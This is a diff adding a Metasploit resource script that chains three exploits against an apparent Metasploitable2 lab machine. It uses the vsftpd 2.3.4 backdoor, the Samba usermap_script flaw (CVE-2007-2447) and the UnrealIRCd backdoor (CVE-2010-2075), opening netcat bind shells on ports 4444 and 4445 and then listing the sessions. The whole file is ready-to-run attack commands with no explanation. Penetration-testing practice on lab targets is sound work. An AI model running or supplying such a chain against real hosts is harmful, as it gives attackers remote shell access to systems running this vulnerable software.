@@ -1,0 +1,39 @@
+# Metasploitable2 Full Exploitation Script
+# Target: 192.168.190.128
+
+# ==============================
+# PHASE 1: vsftpd 2.3.4 Backdoor
+# ==============================
+use exploit/unix/ftp/vsftpd_234_backdoor
+set RHOSTS 192.168.190.128
+set RPORT 21
+run -j
+
+sleep 3
+
+# ==============================
+# PHASE 2: Samba usermap_script (CVE-2007-2447) - Bind Shell
+# ==============================
+use exploit/multi/samba/usermap_script
+set RHOSTS 192.168.190.128
+set RPORT 445
+set PAYLOAD cmd/unix/bind_netcat
+set LPORT 4444
+run -j
+
+sleep 3
+
+# ==============================
+# PHASE 3: UnrealIRCd Backdoor (CVE-2010-2075)
+# ==============================
+use exploit/unix/irc/unreal_ircd_3281_backdoor
+set RHOSTS 192.168.190.128
+set RPORT 6667
+set PAYLOAD cmd/unix/bind_netcat
+set LPORT 4445
+run -j
+
+sleep 5
+
+# Show all sessions
+sessions -l
